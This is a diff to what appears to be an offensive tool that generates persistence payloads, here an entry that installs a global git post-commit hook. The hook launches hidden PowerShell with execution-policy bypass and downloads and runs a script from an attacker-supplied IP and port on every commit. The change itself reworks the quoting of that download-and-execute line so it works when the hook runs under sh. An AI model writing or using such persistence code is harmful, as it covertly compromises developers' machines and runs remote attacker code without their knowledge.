@@ -1028,7 +1028,9 @@ add(C, "git_hook_global", "Git core.hooksPath global (setiap commit)", ps(
     "$h=$d+'\\post-commit';"
     # shebang wajib: git exec hook secara langsung, bukan melalui shell
     "'#!/bin/sh'|Set-Content $h -Force;"
-    "('powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))')|Add-Content $h;"
+    "$u='http://"+IP+":"+PORT+"/s.ps1';"
+    "$l='powershell -w hidden -nop -ep bypass -c '+[char]34+'IEX((New-Object Net.WebClient).DownloadString('+[char]39+$u+[char]39+'))'+[char]34;"
+    "$l|Add-Content $h;"
     # bit exec wajib pada MSYS/git-bash
     "git config --global core.hooksPath $d;"
     "try{& git update-index --chmod=+x $h 2>$null}catch{};"
